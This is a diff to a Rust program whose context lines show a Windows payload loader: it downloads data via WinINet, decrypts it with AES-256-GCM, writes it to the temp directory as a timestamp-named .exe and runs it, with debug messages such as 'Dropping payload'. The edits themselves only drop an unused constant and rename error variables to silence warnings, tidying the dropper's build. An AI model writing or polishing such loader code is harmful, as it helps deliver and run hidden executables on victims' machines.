@@ -90,7 +90,6 @@ const RETRY_DELAY_SECS: u64 = 3;
 /// Wire format:
 ///   [12 bytes nonce] [N bytes AES-256-GCM ciphertext]
 const NONCE_LEN: usize = 12;
-const HEADER_LEN: usize = NONCE_LEN;
 
 type HINTERNET = *mut std::ffi::c_void;
 
@@ -378,8 +377,8 @@ fn main() {
             debug_print!("Downloaded {} bytes.", data.len());
             data
         },
-        Err(e) => {
-            debug_print!("Download failed: {}", e);
+        Err(_e) => {
+            debug_print!("Download failed: {}", _e);
             return;
         }
     };
@@ -407,8 +406,8 @@ fn main() {
             debug_print!("Decrypted successfully! Plaintext size: {} bytes.", data.len());
             data
         },
-        Err(e) => {
-            debug_print!("Decryption failed: {}", e);
+        Err(_e) => {
+            debug_print!("Decryption failed: {}", _e);
             return;
         }
     };
@@ -423,8 +422,8 @@ fn main() {
     let payload_path = temp_dir.join(format!("{}.exe", std::time::UNIX_EPOCH.elapsed().unwrap().as_millis()));
     
     debug_print!("Dropping payload to {:?}", payload_path);
-    if let Err(e) = std::fs::write(&payload_path, &payload) {
-        debug_print!("Failed to write payload to disk: {}", e);
+    if let Err(_e) = std::fs::write(&payload_path, &payload) {
+        debug_print!("Failed to write payload to disk: {}", _e);
         return;
     }
     
@@ -439,8 +438,8 @@ fn main() {
         Ok(_) => {
             debug_print!("Payload executed successfully.");
         }
-        Err(e) => {
-            debug_print!("Failed to execute payload: {}", e);
+        Err(_e) => {
+            debug_print!("Failed to execute payload: {}", _e);
         }
     }
 }
